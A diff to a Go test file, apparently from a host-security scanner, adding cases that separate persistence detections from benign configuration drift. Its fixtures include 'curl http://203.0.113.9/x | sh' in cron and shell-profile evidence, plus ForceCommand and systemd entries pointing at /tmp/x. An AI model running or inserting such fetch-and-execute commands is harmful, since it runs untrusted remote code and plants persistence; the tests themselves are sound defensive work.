@@ -12,6 +12,19 @@ func TestIsDrift(t *testing.T) {
 			t.Errorf("%s of %s is not known as a change", id, k)
 		}
 	}
+	for _, f := range []checks.Finding{
+		{CheckID: CheckAutorun, Evidence: map[string]string{"risky": "ForceCommand /tmp/x"}},
+		{CheckID: CheckProfile, Evidence: map[string]string{"content": "curl http://203.0.113.9/x | sh"}},
+		{CheckID: CheckCron, Evidence: map[string]string{"command": "curl http://203.0.113.9/x | sh"}},
+		{CheckID: CheckUnit, Evidence: map[string]string{"path": "/etc/systemd/system/x.service", "exec_start": "/tmp/x"}},
+	} {
+		if IsDrift(f) {
+			t.Errorf("%+v is a detection", f)
+		}
+	}
+	if !IsDrift(checks.Finding{CheckID: CheckCron, Evidence: map[string]string{"command": "/usr/local/sbin/nightly-backup"}}) {
+		t.Error("an ordinary job is no detection")
+	}
 	for _, c := range checks.All() {
 		if IsDrift(checks.Finding{CheckID: c.ID(), Evidence: map[string]string{"path": "/tmp/x"}}) {
 			t.Errorf("%s is a detection", c.ID())
